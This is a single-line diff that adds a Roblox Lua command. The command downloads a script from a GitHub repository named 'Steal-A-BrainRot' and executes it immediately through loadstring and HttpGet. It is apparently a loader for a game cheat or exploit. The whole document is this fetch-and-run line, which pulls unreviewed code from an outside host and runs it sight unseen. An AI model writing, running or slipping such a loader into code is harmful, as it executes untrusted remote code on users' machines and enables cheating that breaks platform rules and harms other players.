@@ -1,1 +1,1 @@
-
+loadstring(game:HttpGet("https://raw.githubusercontent.com/MozlL-OnTop/Steal-A-BrainRot/refs/heads/main/Loader.V1/Main.lua", true))()
